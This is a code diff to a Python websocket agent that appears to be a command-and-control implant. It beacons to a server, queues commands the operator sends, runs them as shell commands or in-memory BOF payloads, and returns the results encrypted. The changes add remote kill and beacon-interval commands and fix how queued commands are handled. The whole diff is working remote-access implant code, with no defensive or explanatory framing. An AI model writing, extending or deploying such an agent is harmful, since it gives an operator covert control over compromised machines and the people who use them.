@@ -398,8 +398,17 @@ async def connect_to_server():
                                     pass
                             pending_results.clear()
 
-                        # Step 2: Fetch all queued commands (non-blocking)
+                        # Drop leftovers from the previous cycle, then keep
+                        # commands the server already included in checkin_ack.
+                        # Clearing after that drops them; the 2s recv window
+                        # never sees commands that were drained into the ack.
                         pending_commands.clear()
+                        for ack_cmd in reg_data.get('commands') or []:
+                            if isinstance(ack_cmd, dict) and ack_cmd.get('command'):
+                                pending_commands.append({
+                                    'command': ack_cmd.get('command', ''),
+                                    'timestamp': ack_cmd.get('timestamp', ''),
+                                })
                         while True:
                             try:
                                 message = await asyncio.wait_for(websocket.recv(), timeout=2.0)
@@ -451,13 +460,23 @@ async def connect_to_server():
                             # Execute all commands during sleep period
                             for cmd_data in pending_commands:
                                 try:
-                                    if cmd_data.get('command') == '__bof__':
+                                    command = cmd_data.get('command', '')
+                                    if command == '__kill':
+                                        import sys
+                                        sys.exit(0)
+                                    if command.startswith('__set_interval:'):
+                                        try:
+                                            beacon_interval = int(command.split(':', 1)[1])
+                                        except (ValueError, IndexError):
+                                            pass
+                                        continue
+                                    if command == '__bof__':
                                         try:
                                             output = handle_bof(cmd_data['bof_data'])
                                         except NameError:
                                             output = 'BOF loader not enabled in this agent'
                                     else:
-                                        output = execute_command(cmd_data['command'])
+                                        output = execute_command(command)
                                     # Store result for next checkin
                                     pending_results.append({
                                         'type': 'response',
@@ -490,13 +509,18 @@ async def connect_to_server():
 
                             if data.get('type') == 'command':
                                 command = data.get('command', '')
+                                if command == '__kill':
+                                    import sys
+                                    sys.exit(0)
                                 output = execute_command(command)
 
                                 response = {
                                     'type': 'response',
                                     'output': output,
-                                    'command': command
+                                    'command': command,
                                 }
+                                if data.get('command_id'):
+                                    response['command_id'] = data.get('command_id')
                                 encrypted_response = simple_encrypt(json.dumps(response))
                                 await websocket.send(encrypted_response)
 
